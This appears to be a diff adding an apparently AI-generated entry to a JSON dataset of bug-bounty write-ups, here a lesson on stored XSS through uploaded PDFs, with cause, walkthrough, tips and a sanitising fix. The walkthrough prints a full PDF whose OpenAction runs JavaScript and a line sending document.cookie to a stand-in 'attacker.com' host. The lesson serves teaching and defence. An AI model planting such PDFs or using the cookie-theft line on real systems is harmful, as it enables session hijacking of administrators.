@@ -1,5 +1,46 @@
 [
   {
+    "id": "718d2b0f1d9e",
+    "title": "Trojan PDF Uploads Leads To Stored XSS🎯",
+    "url": "https://wadaa.medium.com/trojan-pdf-uploads-leads-to-stored-xss-3bdb14fefbac",
+    "source": {
+      "slug": "medium-tag-writeup",
+      "name": "Medium — #bug-bounty-writeup"
+    },
+    "authors": [
+      "wadaa"
+    ],
+    "program": null,
+    "platform_slug": "self-disclosed",
+    "bounty_raw": null,
+    "published_at": "2026-12-03T12:42:32.000Z",
+    "added_at": "2026-12-04T07:19:59.140Z",
+    "categories": [
+      "xss",
+      "file-upload"
+    ],
+    "severity": "high",
+    "difficulty": "intermediate",
+    "summary_en": "An attacker can upload a specially crafted PDF containing embedded JavaScript to execute malicious code in the context of an administrator or auditor, leading to session hijacking.",
+    "summary_ar": null,
+    "lesson": {
+      "cause": "The application's security model relied solely on shallow validation, checking only the file extension (.pdf) and the MIME type (a label like application/pdf that tells the computer what a file is). It failed to perform deep content inspection of the PDF's internal structure, which allows for executable directives. Specifically, the PDF format supports objects that can trigger actions, such as /OpenAction and /JS, which the server did not strip or block. This allowed a 'Trojan PDF' to be stored on the server and served to high-privileged users.",
+      "walkthrough": "RECON\n1. The researcher identified a document upload feature on a financial platform used for submitting identification and compliance forms.\nhttps://target.com/upload-documents\nWhy: Upload forms are high-value targets because they often handle files that are later viewed by administrators (a user with high-level access to a system).\n\nDISCOVERY\n2. The researcher tested the upload filter by attempting to upload various file types and observed that only .pdf files were accepted.\n3. They realized that while the file type was restricted, the content of the PDF was not being sanitized (cleaned of dangerous code).\n\nEXPLOITATION\n4. The researcher prepared a raw PDF structure manually to include a JavaScript payload. They started with the PDF header.\n%PDF-1.5\nWhy: This tells the computer that the file follows version 1.5 of the PDF standard.\n5. They created a 'Catalog' object, which acts as the table of contents for the PDF.\n1 0 obj << /Type /Catalog /Pages 2 0 R /OpenAction 3 0 R >> endobj\nWhy: The /OpenAction instruction tells the PDF reader to do something specific the moment the file is opened.\n6. They defined the page structure.\n2 0 obj << /Type /Pages /Kids [4 0 R] /Count 1 >> endobj\nWhy: This sets up a single page so the PDF appears valid to a reader.\n7. They inserted the malicious 'Action' object containing the JavaScript payload.\n3 0 obj << /Type /Action /S /JavaScript /JS (app.alert(\"XSS Payload Executed\")) >> endobj\nWhy: /S /JavaScript tells the reader to use its built-in JavaScript engine, and /JS contains the code (an alert box) to run.\n8. They defined the physical dimensions of the page.\n4 0 obj << /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >> endobj\nWhy: This ensures the PDF has a standard letter-sized page layout.\n9. They added the 'trailer' to point the reader back to the start of the document.\ntrailer << /Root 1 0 R >> %%EOF\nWhy: This is the standard way to end a PDF file so it loads correctly.\n10. The researcher uploaded this 'Trojan PDF' to the target site.\n\nIMPACT\n11. When an administrator views the document, the JavaScript executes. To prove high impact, the researcher noted a payload could steal cookies (small files used to keep you logged in).\nvar cookies = document.cookie; fetch('https://attacker.com/steal?data=' + cookies);\nWhy: This sends the administrator's secret login session to the attacker's server, allowing the attacker to take over their account.",
+      "example": "Imagine a website called 'resume-builder.example' where you upload a PDF resume. The site checks that the file ends in '.pdf'. An attacker creates a PDF that looks like a resume but contains a hidden instruction: 'When opened, send the viewer's login password to attacker.example'. The attacker uploads this resume for a job opening. When the HR manager opens the file in their browser or Adobe Reader, the hidden code runs instantly, stealing the manager's access to the entire company database. This works because the website trusted the file extension without looking for hidden 'Action' commands inside the file.",
+      "takeaway": "When hunting for bugs, never assume a 'static' file like a PDF or SVG is safe; if a file format supports internal objects or scripts, it is a potential XSS vector. Look for upload features where files are viewed by other users (admins, support staff) and test if the server strips dangerous tags like /JS or /OpenAction. A common beginner mistake is thinking XSS only happens in text fields; in reality, any data the server stores and displays back to users can be a carrier. Use tools like 'qpdf' or 'pdfid' to inspect PDF structures for hidden scripts.",
+      "fix": "The fix requires a multi-layered approach: First, use a server-side library like 'pikepdf' to parse and 'sanitize' (clean) every uploaded PDF by explicitly removing /JS, /JavaScript, and /OpenAction objects. Second, serve uploaded files with the 'Content-Disposition: attachment' header, which forces the browser to download the file instead of opening it directly in the browser window where scripts can run. \n\nExample fix using Python:\nimport pikepdf\npdf = pikepdf.open('user_upload.pdf')\n# Logic to iterate and remove /OpenAction and /JS entries\npdf.save('sanitized_output.pdf')",
+      "cause_ar": null,
+      "walkthrough_ar": null,
+      "example_ar": null,
+      "takeaway_ar": null,
+      "fix_ar": null
+    },
+    "excerpt": "_When the file upload accepts a PDF, but the PDF accepts arbitrary JavaScript execution. It’s not just a document; it’s an execution vector._ > **_Disclaimer:_**Based on a real-world vulnerability pattern. All target details and paths have been anonymized or generalized. File upload functionality is a common feature in regulatory and financial platforms. Users submit identification, prospectuses, and compliance forms. A naive security implementation might validate the file extension (e.g., `.pdf`) and the MIME type, thinking the job is done. The job is not done. In the world of PDF forensics,",
+    "ai_generated": true,
+    "engagement": null,
+    "score": 53
+  },
+  {
     "id": "3f9a95a03ea5",
     "title": "How I Found a Critical Stored XSS on Royco, Proved On-Chain Fund Theft, and Got $0 After 4 Months…",
     "url": "https://medium.com/@w0lf3ense/how-i-found-a-critical-stored-xss-on-royco-proved-on-chain-fund-theft-and-got-0-after-4-months-0369d03bdc64",
